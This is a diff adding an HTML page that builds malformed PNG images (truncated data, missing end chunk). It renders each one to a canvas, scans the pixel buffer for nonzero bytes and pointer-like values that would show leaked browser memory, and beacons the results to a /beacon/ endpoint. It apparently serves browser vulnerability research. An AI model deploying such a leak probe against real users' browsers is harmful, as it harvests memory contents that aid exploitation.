@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>v998-trunc-png-leakscan</title></head>
+<body>
+<pre id="out" style="white-space:pre-wrap;font-size:12px"></pre>
+<script>
+function qs(name, def){ var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)')); return m ? decodeURIComponent(m[1]) : def; }
+var RUN = qs('cb', '998a');
+var LOG = [];
+function bk(tag, msg){ var line=tag+"|"+msg; LOG.push(line); try{ var im=new Image(); im.src='/beacon/'+encodeURIComponent(tag)+'?d='+encodeURIComponent(String(msg))+'&t='+Date.now()+'&s=1&run='+encodeURIComponent(RUN);}catch(e){} }
+function flush(){ var p=document.getElementById('out'); if(p) p.textContent=LOG.join("\n"); document.title="done:"+LOG.length; bk("DONE","lines="+LOG.length); }
+function scanBytes(u8, limit){ limit=limit||u8.length; var max=Math.min(limit,u8.length); var nonZero=0,firstNZ=-1,samples=[]; for(var i=0;i<max;i++){ if(u8[i]!==0){ nonZero++; if(firstNZ<0) firstNZ=i; if(samples.length<16) samples.push(i+":"+u8[i]); } } var ptrLike=0; var dv=new DataView(u8.buffer,u8.byteOffset,u8.byteLength); for(var off=0; off+8<=max; off+=8){ try{ var lo=dv.getUint32(off,true), hi=dv.getUint32(off+4,true); if(hi>=0&&hi<=0xffff){ var v=hi*0x100000000+lo; if(v>=0x100000000&&v<0x900000000) ptrLike++; } }catch(e){} } return {len:u8.length, scanned:max, nonZero:nonZero, firstNZ:firstNZ, ptrLike:ptrLike, samples:samples}; }
+function logTest(name,obj){ bk('TEST', name+'|'+JSON.stringify(obj)); }
+
+// CRC32 for PNG chunks
+var crcTable = (function(){ var c, table=[]; for(var n=0;n<256;n++){ c=n; for(var k=0;k<8;k++){ c = (c&1)?(0xEDB88320^(c>>>1)):(c>>>1); } table[n]=c; } return table; })();
+function crc32(buf){ var c=0xFFFFFFFF; for(var i=0;i<buf.length;i++){ c = crcTable[(c ^ buf[i]) & 0xFF] ^ (c >>> 8); } return (c ^ 0xFFFFFFFF) >>> 0; }
+function u32be(n){ return [(n>>>24)&255,(n>>>16)&255,(n>>>8)&255,n&255]; }
+function strBytes(s){ var a=[]; for(var i=0;i<s.length;i++) a.push(s.charCodeAt(i)); return a; }
+function adler32(data){ var a=1,b=0; for(var i=0;i<data.length;i++){ a=(a+data[i])%65521; b=(b+a)%65521; } return ((b<<16)|a)>>>0; }
+function chunk(type, data){ var t=strBytes(type); var len=u32be(data.length); var body=t.concat(data); var crc=u32be(crc32(new Uint8Array(body))); return len.concat(body,crc); }
+function makePng(w,h, opts){
+  opts = opts||{};
+  // IHDR
+  var ihdr=[(w>>>24)&255,(w>>>16)&255,(w>>>8)&255,w&255,(h>>>24)&255,(h>>>16)&255,(h>>>8)&255,h&255,8,6,0,0,0]; // 8-bit RGBA
+  // raw image: filter 0 per row + RGBA
+  var raw=[]; 
+  for(var y=0;y<h;y++){ raw.push(0); for(var x=0;x<w;x++){ raw.push(255,0,0,255); } }
+  // zlib: CMF/FLG + blocks + adler32
+  var cmf=0x78, flg=0x01; // no compression-like simple store blocks; actually use stored blocks
+  function storedBlocks(data){
+    var out=[cmf,flg];
+    var i=0;
+    while(i<data.length){
+      var remain=data.length-i;
+      var n=Math.min(65535, remain);
+      var bfinal = (i+n>=data.length)?1:0;
+      out.push(bfinal); // header byte (BFINAL + BTYPE 00)
+      out.push(n & 255, (n>>>8)&255);
+      out.push((~n)&255, ((~n)>>>8)&255);
+      for(var j=0;j<n;j++) out.push(data[i+j]);
+      i+=n;
+    }
+    var ad=u32be(adler32(data));
+    out=out.concat(ad);
+    return out;
+  }
+  var z = storedBlocks(raw);
+  if (opts.truncIdatBytes && opts.truncIdatBytes < z.length){ z = z.slice(0, opts.truncIdatBytes); }
+  var idatData = z;
+  var png = [137,80,78,71,13,10,26,10];
+  png = png.concat(chunk('IHDR', ihdr));
+  if (opts.omitIend){
+    png = png.concat(chunk('IDAT', idatData));
+  } else {
+    png = png.concat(chunk('IDAT', idatData));
+    png = png.concat(chunk('IEND', []));
+  }
+  if (opts.extraTrailing){ for(var k=0;k<opts.extraTrailing;k++) png.push(0x41); }
+  return new Uint8Array(png);
+}
+
+function loadImgFromBytes(bytes){ return new Promise(function(res){
+  try{
+    var blob=new Blob([bytes],{type:'image/png'});
+    var url=URL.createObjectURL(blob);
+    var img=new Image();
+    var done=false;
+    function fin(status, im){ if(done) return; done=true; try{URL.revokeObjectURL(url);}catch(e){} res({status:status, img:im, w:im?im.naturalWidth:0, h:im?im.naturalHeight:0}); }
+    img.onload=function(){ fin('load', img); };
+    img.onerror=function(){ fin('error', img); };
+    setTimeout(function(){ fin('timeout', img); }, 3000);
+    img.src=url;
+  }catch(e){ res({status:'throw', err:String(e)}); }
+}); }
+
+async function testCase(name, bytes, w,h){
+  try{
+    var r = await loadImgFromBytes(bytes);
+    if (r.status !== 'load'){
+      bk('CASE', name+'|status='+r.status+' len='+bytes.length);
+      return;
+    }
+    var c=document.createElement('canvas'); c.width=w; c.height=h; var ctx=c.getContext('2d');
+    ctx.clearRect(0,0,w,h);
+    try { ctx.drawImage(r.img,0,0); } catch(e){ bk('CASE', name+'|status=load drawErr='+String(e)); return; }
+    try {
+      var id=ctx.getImageData(0,0,w,h);
+      var s=scanBytes(id.data);
+      bk('CASE', name+'|status=load nw='+r.w+' nh='+r.h+' scan='+JSON.stringify(s));
+    } catch(e){ bk('CASE', name+'|status=load getErr='+String(e)); }
+  }catch(e){ bk('CASE_ERR', name+'|'+String(e)); }
+}
+
+async function run(){
+  bk('BOOT','v998 trunc/png leakscan run='+RUN);
+  bk('CAPS', JSON.stringify({canvas2d:!!document.createElement('canvas').getContext('2d'), blob:(typeof Blob!=='undefined')}));
+
+  // baseline valid
+  await testCase('valid_16x16', makePng(16,16), 16,16);
+  await testCase('valid_64x64', makePng(64,64), 64,64);
+
+  // truncated IDAT variants
+  var full = makePng(64,64);
+  // find IDAT start roughly: after PNG sig (8) + IHDR chunk (12+13)
+  await testCase('trunc_idat_half', makePng(64,64,{truncIdatBytes: Math.floor(makePng(64,64).length/4)}), 64,64);
+  await testCase('trunc_idat_small', makePng(64,64,{truncIdatBytes: 32}), 64,64);
+  await testCase('trunc_idat_tiny', makePng(64,64,{truncIdatBytes: 8}), 64,64);
+  await testCase('omit_iend', makePng(32,32,{omitIend:true}), 32,32);
+  await testCase('trunc_idat_omit_iend', makePng(32,32,{truncIdatBytes:16, omitIend:true}), 32,32);
+
+  // different sizes
+  await testCase('trunc_idat_128', makePng(128,128,{truncIdatBytes: 40}), 128,128);
+  await testCase('trunc_idat_8', makePng(8,8,{truncIdatBytes: 10}), 8,8);
+
+  bk('SUMMARY','done');
+  bk('VERDICT','LEAKSCAN_COMPLETE');
+  flush();
+}
+
+run().catch(function(e){ bk('FATAL', String(e)); flush(); });
+</script>
+</body></html>
